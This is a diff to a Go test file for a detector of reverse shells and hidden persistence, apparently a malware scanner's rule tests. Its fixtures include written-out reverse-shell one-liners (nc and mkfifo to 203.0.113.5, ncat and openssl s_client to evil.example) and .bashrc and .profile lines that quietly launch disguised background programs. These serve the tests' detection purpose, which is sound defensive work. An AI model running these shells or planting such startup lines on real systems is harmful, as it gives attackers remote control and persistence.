@@ -143,5 +143,14 @@ func rulePrecisionCases() []precisionCase {
 		{"classic named pipe shell", "revshell_nc_mkfifo", "revshell_nc_mkfifo", ".sh", "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 203.0.113.5 4444 >/tmp/f\n", true},
 		{"named pipe shell with bash", "revshell_nc_mkfifo", "revshell_nc_mkfifo", ".php", `<?php exec("mkfifo /var/tmp/p; ncat evil.example 443 0</var/tmp/p | bash >/var/tmp/p 2>&1");`, true},
 		{"named pipe shell over TLS", "revshell_nc_mkfifo", "revshell_nc_mkfifo", ".sh", "mkfifo /tmp/s\n# filler\n/bin/sh -i < /tmp/s 2>&1 | openssl s_client -quiet -connect evil.example:443 > /tmp/s\n", true},
+		// Hidden background programs in startup content.
+		{"hidden program among normal lines", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "# .bashrc\nexport PATH=$PATH:~/bin\nnohup /home/alice/.cache/kworker -c x >/dev/null 2>&1 &\nalias ll='ls -l'\n", true},
+		{"hidden program alone", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "nohup /home/alice/.cache/kworker -c x >/dev/null 2>&1 &\n", true},
+		{"temporary program with a trailing comment", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "alias ll='ls -l'\nif true; then setsid bash /dev/shm/x & # update\nfi\n", true},
+		{"hidden file run in the background", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".profile", "umask 022\nnohup ./.x&\n", true},
+		{"program deep in a hidden directory", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "# .bashrc\nnohup ~/.config/htop/defunct &\nalias ll='ls -l'\n", true},
+		{"deploy script starting a server", "", "backdoor_bashrc_injection", ".sh", "#!/bin/bash\nexport PATH=/usr/local/bin:$PATH\ncd /srv/app\nnohup .venv/bin/gunicorn app:app > /tmp/app.log 2>&1 &\nnohup php artisan queue:work >> storage/worker.log 2>&1 &\n", false},
+		{"startup file starting a normal program", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "# .bashrc\nnohup /usr/bin/ssh-agent -D > /tmp/agent.log 2>&1 &\nalias ll='ls -l'\n", false},
+		{"foreground program", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "# .bashrc\nnohup /tmp/setup.sh && echo done\n", false},
 	}
 }
